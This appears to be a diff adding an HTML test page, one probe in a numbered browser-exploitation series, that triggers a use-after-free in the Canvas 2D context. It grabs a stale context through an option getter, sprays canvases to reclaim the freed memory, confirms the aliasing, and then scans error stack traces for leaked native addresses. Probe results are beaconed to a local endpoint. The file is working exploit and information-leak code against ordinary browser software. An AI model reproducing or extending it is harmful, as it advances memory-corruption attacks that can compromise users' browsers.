@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p884 — Error().stack deep-ret from the Canvas UAF semantic path.
+//
+// LAW (p630): Error().stack on 14.10 has "url:line:col only, zero native
+// addresses". BUT: that was from a top-level throw() WITHOUT touching
+// the Canvas API. The Canvas UAF's putImageData and getTransform
+// dispatches go DEEPER into the engine than a raw throw. If the error
+// path traverses the reclaimed CanvasRenderingContext2D region, the
+// stack might carry internal frame addresses.
+//
+// shapes:
+//   S1: putImageData with OOB coords on the stale ctx (IndexSizeError)
+//   S2: putImageData with negative coords (DomainError?)
+//   S3: createImageData with enormous size (allocation error)
+//   S4: setTransform with non-finite values (TypeError?)
+//   S5: getImageData with a corrupted canvas state (assert?)
+//   S6: drawImage with self-reference (infinite loop?)
+//   S7: the multi-depth stack from catch-in-catch around Canvas
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p884-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+var PTR_LIKE = /(?:0x[0-9a-fA-F]{6,})|(?:\b[0-9A-Fa-f]{8,}\b)/g;
+
+function scanStack(err){
+  var msg = String(err);
+  var stack = err.stack || '';
+  var hits = [];
+  // find hex-like sequences > 8 chars
+  var matches = stack.match(PTR_LIKE);
+  if (matches) hits.push('stack-hex: ' + matches.join(' '));
+  if (msg.match(PTR_LIKE)) hits.push('msg-hex: ' + msg.match(PTR_LIKE).join(' '));
+  // look for anything that could be a non-JS frame line
+  var lines = stack.split('\n');
+  var nonJsLines = 0;
+  for (var i = 0; i < lines.length; i++){
+    if (lines[i].indexOf('.js') < 0 && lines[i].indexOf(':') > 0 &&
+        !lines[i].match(/^\s*$/) && !lines[i].match(/Error|error|at global/)){
+      nonJsLines++;
+      hits.push('nonJS-line[' + i + ']: ' + lines[i].slice(0, 50));
+    }
+  }
+  return {msg: msg.slice(0, 80), stackLen: stack.length, stackFirst: stack.slice(0, 80),
+          nonJsLines: nonJsLines, hits: hits};
+}
+
+function main(){
+  bk('BOOT','Error().stack deep-ret from Canvas');
+
+  // reproduce the alias pair
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){ stale = c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale){ bk('FAIL','no-stale'); return; }
+  var ctxs = [];
+  for (var i = 0; i < 300; i++){
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1-9999.99)>=0.01){ bk('FAIL','no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL','no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  bk('S0-OK', 'aliasIdx=' + idx);
+
+  // S1: putImageData OOB coords
+  try{
+    var id = new ImageData(4, 1);
+    stale.putImageData(id, 9999, 9999);
+    bk('S1', 'putImageData OOB did NOT throw');
+  }catch(e){
+    var r = scanStack(e);
+    bk('S1', 'threw=' + r.msg + ' stackLen=' + r.stackLen +
+       ' nonJS=' + r.nonJsLines + (r.hits.length ? ' HITS:' + r.hits.join(';') : ''));
+  }
+
+  // S2: negative coords
+  try{
+    stale.putImageData(id, -1, -1);
+    bk('S2', 'putImageData negative did NOT throw');
+  }catch(e){
+    var r2 = scanStack(e);
+    bk('S2', 'threw=' + r2.msg + ' stackLen=' + r2.stackLen +
+       ' nonJS=' + r2.nonJsLines);
+  }
+
+  // S3: createImageData enormous
+  try{
+    var huge = document.createElement('canvas').getContext('2d');
+    var big = huge.createImageData(999999, 999999);
+    bk('S3', 'createImageData enormous succeeded');
+  }catch(e){
+    var r3 = scanStack(e);
+    bk('S3', 'threw=' + r3.msg + ' stackLen=' + r3.stackLen +
+       ' nonJS=' + r3.nonJsLines + (r3.hits.length ? ' HITS:' + r3.hits.join(';') : ''));
+  }
+
+  // S4: setTransform with non-finite
+  try{
+    stale.setTransform(NaN, Infinity, -Infinity, NaN, NaN, Infinity);
+    bk('S4', 'setTransform non-finite did NOT throw');
+  }catch(e){
+    var r4 = scanStack(e);
+    bk('S4', 'threw=' + r4.msg);
+  }
+
+  // S5: drawImage with self-reference
+  try{
+    var selfCanvas = document.createElement('canvas');
+    selfCanvas.width = 48; selfCanvas.height = 1;
+    var selfCtx = selfCanvas.getContext('2d');
+    selfCtx.fillStyle = '#ff0000'; selfCtx.fillRect(0,0,48,1);
+    // draw selfCanvas ONTO ITSELF (infinite ref)
+    selfCtx.drawImage(selfCanvas, 0, 0);
+    bk('S5', 'drawImage self-reference did NOT throw');
+  }catch(e){
+    var r5 = scanStack(e);
+    bk('S5', 'threw=' + r5.msg);
+  }
+
+  // S6: the deep nest — try to get a stack that goes through the Engine
+  try{
+    function deepThrow(level){
+      if (level === 0) {
+        // throw from INSIDE a canvas API call
+        try{
+          stale.putImageData(new ImageData(0, 0), -1, -1);  // 0x0 ImageData
+        }catch(e2){
+          throw new Error('caught-inside: ' + e2.message + '\ncanvas-stack\n' + e2.stack);
+        }
+        return;
+      }
+      deepThrow(level - 1);
+    }
+    deepThrow(5);
+  }catch(e){
+    var r6 = scanStack(e);
+    bk('S6', 'deep-throw stackLen=' + r6.stackLen + ' nonJS=' + r6.nonJsLines +
+       ' lines=' + (e.stack || '').split('\n').length +
+       ' first80=' + (e.stack || '').slice(0, 80));
+  }
+
+  // S7: try to read a Canvas2D object's string representation
+  try{
+    var s = String(stale);  // canvas object toString
+    bk('S7', 'canvas-String: ' + s.slice(0, 80));
+    var protoChain = [];
+    var p = Object.getPrototypeOf(stale);
+    while (p){ protoChain.push(p.constructor.name || 'unknown'); p = Object.getPrototypeOf(p); }
+    bk('S7b', 'protoChain: ' + protoChain.join(' → '));
+  }catch(e){ bk('S7-ERR', String(e).slice(0,60)); }
+
+  bk('DONE','Error().stack deep-ret complete');
+}
+main();
+</script>
+</body>
+</html>
